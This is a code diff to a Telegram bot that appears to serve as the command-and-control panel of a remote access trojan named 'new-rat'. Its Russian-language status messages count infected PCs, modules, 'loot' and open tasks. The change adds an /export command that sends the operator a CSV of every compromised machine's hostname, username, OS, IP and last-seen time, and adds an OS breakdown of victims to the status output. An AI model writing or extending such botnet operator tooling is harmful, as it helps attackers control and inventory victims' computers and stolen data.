@@ -317,12 +317,23 @@ class Bot:
         await self.say(cq, f"📊 ПК {st['online']}/{st['total']} · модулей {st['modules']} · "
                            f"добычи {st['loot']} · задач {st['open_tasks']}")
 
+    async def cmd_export(self, msg: Message) -> None:
+        rows = await store.all_agents()
+        lines = ["id,hostname,username,os,version,ip,last_seen"]
+        for r in rows:
+            lines.append(",".join('"' + str(r[k]).replace('"', "'") + '"' for k in
+                                  ("id", "hostname", "username", "os", "version", "ip", "last_seen")))
+        await msg.answer_document(BufferedInputFile(("\n".join(lines)).encode(), filename="agents.csv"))
+
     async def cmd_status(self, msg: Message) -> None:
         st = await store.status_counts()
+        dist = await store.os_dist()
+        oline = " · ".join(f"{r['os'] or '?'} {r['n']}" for r in dist[:6])
         await msg.answer(
             f"📊 <b>new-rat</b> v{html.escape(config.AGENT_VERSION)}\n"
             f"ПК: {st['online']} онлайн / {st['total']} всего\n"
-            f"модулей {st['modules']} · добычи {st['loot']} · открытых задач {st['open_tasks']}",
+            f"модулей {st['modules']} · добычи {st['loot']} · открытых задач {st['open_tasks']}\n"
+            f"ОС: {html.escape(oline)}\n/export — CSV",
             reply_markup=self.menu())
 
     async def cmd_find(self, msg: Message) -> None:
@@ -951,6 +962,7 @@ def build_router(bot: Bot) -> Router:
     r.message(Command("list"))(bot.cmd_list)
     r.message(Command("find"))(bot.cmd_find)
     r.message(Command("status"))(bot.cmd_status)
+    r.message(Command("export"))(bot.cmd_export)
     r.message(Command("modules"))(bot.cmd_modules)
     r.message(Command("module"))(bot.cmd_module)
     r.message(Command("mdelete"))(bot.cmd_mdelete)
